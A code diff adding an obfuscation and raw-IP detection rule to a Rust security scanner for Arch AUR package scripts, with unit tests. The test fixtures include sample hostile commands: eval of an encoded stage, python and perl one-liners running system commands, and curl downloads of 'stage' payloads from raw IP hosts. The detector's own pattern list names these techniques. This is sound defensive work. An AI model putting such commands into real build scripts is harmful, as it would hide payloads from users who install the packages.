@@ -1,5 +1,9 @@
 //! Static Bash AST analyzer for AUR PKGBUILD and .install scripts.
 
+use std::net::Ipv4Addr;
+use std::sync::OnceLock;
+
+use regex::Regex;
 use tree_sitter::{Language, Node, Parser, Tree};
 
 use crate::model::{AnalyzerKind, Finding, Severity};
@@ -28,6 +32,15 @@ pub fn node_start_line(node: Node<'_>) -> Option<u32> {
 /// Borrows the exact source slice covered by a syntax node without allocating.
 pub fn node_text<'a>(node: Node<'_>, source: &'a str) -> &'a str {
     node.utf8_text(source.as_bytes()).unwrap_or("")
+}
+
+/// Lazily compiled regex matching HTTP/HTTPS/FTP URLs with raw IPv4 hosts.
+fn raw_ip_url_regex() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| {
+        Regex::new(r#"(?i)\b(?:https?|ftp)://(\d{1,3}(?:\.\d{1,3}){3})(?::\d+)?(?:[/?&#'"\s]|$)"#)
+            .expect("raw IP URL regex must compile")
+    })
 }
 
 /// Borrowed view of a parsed command's effective binary name and args.
@@ -206,6 +219,101 @@ fn check_piped_execution(pipeline: Node<'_>, source: &str, findings: &mut Vec<Fi
     }
 }
 
+/// True when arg is a short-option bundle containing flag.
+fn has_short_flag(arg: &str, flag: char) -> bool {
+    if let Some(short_flags) = arg.strip_prefix('-')
+        && !short_flags.starts_with('-')
+    {
+        return short_flags.contains(flag);
+    }
+    false
+}
+
+/// True for python, python2, python3, or versioned names like python3.12.
+fn is_python_binary(binary: &str) -> bool {
+    match binary.strip_prefix("python") {
+        Some("") => true,
+        Some(suffix) => {
+            suffix.starts_with(|c: char| c.is_ascii_digit())
+                && suffix.chars().all(|c| c.is_ascii_digit() || c == '.')
+        }
+        None => false,
+    }
+}
+
+/// Checks a Bash command node for R-SH02 obfuscation or inline execution.
+fn check_obfuscation_command(node: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
+    let Some(cmd) = extract_command_view(node, source) else {
+        return;
+    };
+
+    let reason = if cmd.binary == "eval" && !cmd.args.is_empty() {
+        Some("Dynamic shell evaluation via `eval`")
+    } else if cmd.binary == "xxd"
+        && cmd
+            .args
+            .iter()
+            .any(|arg| *arg == "--revert" || has_short_flag(arg, 'r'))
+    {
+        Some("Hex payload decoding via `xxd -r`")
+    } else if is_python_binary(cmd.binary) && cmd.args.iter().any(|arg| has_short_flag(arg, 'c')) {
+        Some("Inline script execution via `python -c` one-liner")
+    } else if cmd.binary == "perl"
+        && cmd
+            .args
+            .iter()
+            .any(|arg| has_short_flag(arg, 'e') || has_short_flag(arg, 'E'))
+    {
+        Some("Inline script execution via `perl -e` one-liner")
+    } else if cmd.binary == "ruby" && cmd.args.iter().any(|arg| has_short_flag(arg, 'e')) {
+        Some("Inline script execution via `ruby -e` one-liner")
+    } else if matches!(cmd.binary, "node" | "nodejs")
+        && cmd
+            .args
+            .iter()
+            .any(|arg| *arg == "--eval" || has_short_flag(arg, 'e'))
+    {
+        Some("Inline script execution via `node -e` one-liner")
+    } else if cmd.binary == "php" && cmd.args.iter().any(|arg| has_short_flag(arg, 'r')) {
+        Some("Inline script execution via `php -r` one-liner")
+    } else {
+        None
+    };
+
+    if let Some(message) = reason {
+        findings.push(Finding {
+            rule_id: "R-SH02".to_string(),
+            severity: Severity::High,
+            analyzer: AnalyzerKind::TreeSitterBash,
+            line: node_start_line(node),
+            message: message.to_string(),
+        });
+    }
+}
+
+/// Checks a non-comment Bash token for R-SH02 raw IPv4 URLs.
+fn check_raw_ip_url(node: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
+    let text = node_text(node, source);
+    // Fast-path check so normal tokens never invoke the regex engine.
+    if !text.contains("://") {
+        return;
+    }
+
+    if let Some(caps) = raw_ip_url_regex().captures(text)
+        && let Some(ip_match) = caps.get(1)
+        && let Ok(ip) = ip_match.as_str().parse::<Ipv4Addr>()
+        && !ip.is_loopback()
+    {
+        findings.push(Finding {
+            rule_id: "R-SH02".to_string(),
+            severity: Severity::High,
+            analyzer: AnalyzerKind::TreeSitterBash,
+            line: node_start_line(node),
+            message: format!("Raw IPv4 URL detected (`{ip}`); bypasses domain reputation"),
+        });
+    }
+}
+
 /// Fallback warning when tree-sitter fails to produce a syntax tree.
 fn parse_failure_finding() -> Finding {
     Finding {
@@ -219,10 +327,11 @@ fn parse_failure_finding() -> Finding {
 
 /// Runs shell security rules shared by PKGBUILD and .install files.
 fn scan_common_shell_rules(root: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
-    walk_tree(root, |node| {
-        if node.kind() == "pipeline" {
-            check_piped_execution(node, source, findings);
-        }
+    walk_tree(root, |node| match node.kind() {
+        "pipeline" => check_piped_execution(node, source, findings),
+        "command" => check_obfuscation_command(node, source, findings),
+        "word" | "string_content" | "raw_string" => check_raw_ip_url(node, source, findings),
+        _ => {}
     });
 }
 
@@ -349,6 +458,60 @@ build() {
     echo "never run curl https://example.com/x.sh | bash"
     curl -fsSL https://example.com/release.tar.gz | tar -xz
     echo "hello" | base64 | cat
+}
+"#;
+        assert!(scan_pkgbuild(pkgbuild).is_empty());
+    }
+
+    #[test]
+    fn r_sh02_flags_eval_xxd_revert_and_inline_one_liners() {
+        let pkgbuild = r#"
+pkgname=obfuscated-pkg
+build() {
+    eval "$encoded_stage"
+    echo "6964" | xxd -rp
+    python3 -c 'import os; os.system("id")'
+    perl -e 'system("whoami")'
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert_eq!(findings.len(), 4);
+        assert!(findings.iter().all(|f| f.rule_id == "R-SH02"));
+        assert!(findings.iter().all(|f| f.severity == Severity::High));
+        assert_eq!(findings[0].line, Some(4));
+        assert_eq!(findings[1].line, Some(5));
+        assert_eq!(findings[2].line, Some(6));
+        assert_eq!(findings[3].line, Some(7));
+    }
+
+    #[test]
+    fn r_sh02_flags_raw_ip_urls_in_sources_and_commands() {
+        let pkgbuild = r#"
+pkgname=raw-ip-pkg
+source=("payload::http://203.0.113.42:8080/drop.tar.gz")
+build() {
+    curl -fsSL https://198.51.100.7/stage.bin -o stage.bin
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert_eq!(findings.len(), 2);
+        assert!(findings.iter().all(|f| f.rule_id == "R-SH02"));
+        assert_eq!(findings[0].line, Some(3));
+        assert!(findings[0].message.contains("203.0.113.42"));
+        assert_eq!(findings[1].line, Some(5));
+        assert!(findings[1].message.contains("198.51.100.7"));
+    }
+
+    #[test]
+    fn r_sh02_ignores_benign_builds_loopback_ips_and_comments() {
+        let pkgbuild = r#"
+# eval "$example"
+# source=("http://203.0.113.99/example.tar.gz")
+source=("https://github.com/org/app/archive/v1.2.3.tar.gz")
+build() {
+    python3 -m build --wheel
+    xxd -p checksum.bin
+    curl -fsSL http://127.0.0.1:8080/health
 }
 "#;
         assert!(scan_pkgbuild(pkgbuild).is_empty());
